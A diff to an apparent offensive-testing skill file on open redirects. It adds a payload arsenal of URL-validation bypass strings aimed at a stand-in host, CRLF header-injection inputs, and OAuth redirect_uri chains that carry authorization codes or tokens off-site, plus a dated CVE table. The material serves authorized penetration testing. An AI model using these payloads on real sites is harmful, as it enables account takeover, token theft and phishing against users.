@@ -1,7 +1,7 @@
 ---
 name: godmode-open-redirect
-description: "Open redirect testing for authorized web/API engagements: detect redirect sinks (redirect/return/next/url/callback params, Location headers, meta/JS redirects), bypass URL-validation filters (scheme tricks, @-userinfo, backslashes, protocol-relative //, whitelisted-host substring/prefix/suffix flaws, encoding, CRLF), and escalate — OAuth/OIDC redirect_uri authorization-code/token theft to account takeover, SSRF pivots via server-side redirects, and credible phishing in auth flows. Load when a parameter controls a redirect/Location, when auditing an OAuth redirect_uri, or when triaging a suspected open redirect."
-version: "1.0.0"
+description: "Open redirect testing for authorized web/API engagements: detect redirect sinks (redirect/return/next/url/callback params, Location headers, meta/JS redirects), bypass URL-validation filters (scheme tricks, @-userinfo, backslashes, protocol-relative //, whitelisted-host substring/prefix/suffix flaws, encoding, CRLF, URL-parser differentials), and escalate — OAuth/OIDC redirect_uri authorization-code/token theft to account takeover, returnTo/next parameter OAuth tampering, SSRF pivots via server-side redirects, and credible phishing in auth flows. Load when a parameter controls a redirect/Location, when auditing an OAuth redirect_uri, or when triaging a suspected open redirect. Companion arsenal.md (filter-bypass + OAuth-chain set) and bypasses.md (parser-differential tree)."
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: web
 surface: "Web application / OAuth authorization flows"
@@ -68,6 +68,14 @@ sources:
     url: "https://www.rfc-editor.org/rfc/rfc9700.html"
     date: "2025-01"
     kind: standard
+  - title: "GitHub Advisory GHSA-p9j2-gv94-2wf4 — Next.js open redirect / SSRF (CVE-2026-64645)"
+    url: "https://github.com/advisories/GHSA-p9j2-gv94-2wf4"
+    date: "2026"
+    kind: advisory
+  - title: "NVD — CVE-2025-67716 (Auth0 nextjs-auth0 returnTo OAuth parameter injection)"
+    url: "https://nvd.nist.gov/vuln/detail/CVE-2025-67716"
+    date: "2025"
+    kind: cve
 ---
 
 # Open Redirect — Offensive Testing Methodology
@@ -229,6 +237,39 @@ A link whose visible host is the real `target.example` but which bounces to an a
 
 ---
 
+## Payload Arsenal
+
+The filter-bypass block above covers the common path. The **full arsenal** — every parser-differential payload class (userinfo, backslash, protocol-relative, encoding layers, host-confusion control chars, IDN/ideographic dots, CRLF), per-sink variants (`Location` header vs JS `location` vs meta-refresh), and the complete OAuth/OIDC `redirect_uri` + `returnTo`/`next` token-theft chains — is in [`arsenal.md`](arsenal.md).
+
+```text
+# Confirm off-site (canary = your host):  ?next=https://canary.your-lab.test
+# Core bypass set (from least to most exotic):
+//evil.test            /\/evil.test          /%2f%2fevil.test        \/\/evil.test
+https://target.example@evil.test            https://evil.test%2f@target.example
+https://target.example.evil.test            https://evil.test/target.example
+https://evil-target.example                 https:evil.test          https:/evil.test
+https://evil.test%09.target.example         https://evil.test%00.target.example
+https://evil.test#.target.example           https://evil.test?.target.example
+https://evil.test%E3%80%82target.example     (ideographic full stop . normalizes to dot)
+%0d%0aLocation:%20https://evil.test           (CRLF -> header injection, if it reaches Location)
+```
+
+```text
+# OAuth/OIDC escalation (test accounts + your collector only):
+# A) trusted-host open redirect carries the code off-site:
+/authorize?client_id=APP&response_type=code&redirect_uri=https://target.example/cb?next=//evil.test&scope=openid&state=xyz
+# B) implicit-flow token in fragment, preserved by a client-side redirect at /cb
+/authorize?client_id=APP&response_type=token&redirect_uri=https://target.example/cb&state=xyz
+# C) weak redirect_uri matching at the AS:
+redirect_uri=https://target.example.evil.test/cb        (suffix/contains)
+redirect_uri=https://target.example@evil.test/cb        (userinfo)
+redirect_uri=https://target.example/cb/../../evil        (path normalization)
+# D) returnTo / next OAuth parameter tampering (CVE-2025-67716 class): inject extra OAuth params
+#    or an off-site returnTo that the SDK forwards post-login.
+```
+
+---
+
 ## Current Techniques & Recent CVEs
 
 Keep this table dated and sourced; refresh on every `last_verified` bump.
@@ -240,12 +281,18 @@ Keep this table dated and sourced; refresh on every `last_verified` bump.
 | 2025-01 | **RFC 9700 OAuth Security BCP** mandates **exact** redirect_uri string matching + PKCE for all clients; implicit flow deprecated | OAuth 2.0 deployments | IETF RFC 9700 — use as the remediation standard |
 | ongoing | **Parser-differential bypasses** (`\`, encoded `//`, userinfo `@`) between validator and browser/URL lib | Hand-rolled redirect validators | PayloadsAllTheThings / OWASP |
 | ongoing | **Open redirect → SameSite=Strict CSRF gadget** (client-side redirect counts as same-site) | Sites with client-side redirects | PortSwigger (see `godmode-csrf`) |
+| 2026 | **CVE-2026-64645** — Next.js open redirect + SSRF: a `rewrites()`/`redirects()` rule proxies/redirects to an arbitrary host served from the app origin; can chain to access-control/ATO/XSS | Next.js 12.0.0–<15.5.21, 16.0.0–<16.2.11 | GHSA-p9j2-gv94-2wf4 (High 8.3); patch to 15.5.21 / 16.2.11 |
+| 2025 | **CVE-2025-67716** — Auth0 `nextjs-auth0` `returnTo` input-validation flaw lets attackers inject unintended OAuth query params into the authorization request | `@auth0/nextjs-auth0` < 4.13.0 | NVD (CWE-184); fixed 4.13.0 |
+| 2025 | **@auth0/nextjs-auth0 `returnTo` open redirect** — weak sanitization in the login handler | `@auth0/nextjs-auth0` 4.0.0 | GitHub advisory; fixed 4.0.1 |
+| 2026 | **next-intl middleware open redirect** via URL-parsing discrepancy (CR/LF/tab in pathname) | `next-intl` < 4.9.1 | GHSA-8f24-v5vv-gm5j; fix strips CR/LF/tab |
 
-Never cite a product open-redirect CVE from memory — confirm against the vendor advisory.
+Never cite a product open-redirect CVE from memory — confirm against the vendor advisory. The 2025–2026 pattern is concentrated in JS frameworks/SDKs: `returnTo`/`next`/rewrite handling and URL-parser differentials (CR/LF/tab, backslash). Verify version ranges before citing.
 
 ---
 
-## WAF / Filter / Defense Bypass
+## Bypass Playbook
+
+The reliable strategy is a **parser differential**: find input the *validator* reads as same-host but the *browser/HTTP client* resolves to your host. The **full tree** — every differential class mapped to the validator logic it defeats, the WHATWG-URL vs legacy-parser edge cases, and per-language URL-library quirks — is in [`bypasses.md`](bypasses.md).
 
 ```text
 # Layered encoding against normalising filters:
@@ -256,9 +303,13 @@ evil.test%00.target.example   evil.test%09.target.example   evil.test%E3%80%82ta
 HtTpS://evil.test   https:/evil.test   https:evil.test
 # Split the whitelisted token so a "contains" check passes but the browser resolves to evil:
 https://evil.test/.target.example   https://evil.test#@target.example
+# Backslash normalization (browsers treat \ as /; many validators don't):
+https:/\evil.test    https:\\evil.test    /\evil.test
+# CR/LF/tab in the path (the next-intl CVE class) — validator trims differently than the router:
+/redirect?next=/%0a//evil.test   /%09//evil.test
 ```
 
-The reliable strategy is a **parser differential**: find input the *validator* reads as same-host but the *browser/HTTP client* resolves to your host. Confirm the actual landing page — reflection isn't redirection.
+Confirm the actual landing page — reflection isn't redirection — and test the exact URL library the target uses (validator and consumer disagreeing is the bug).
 
 ---
 
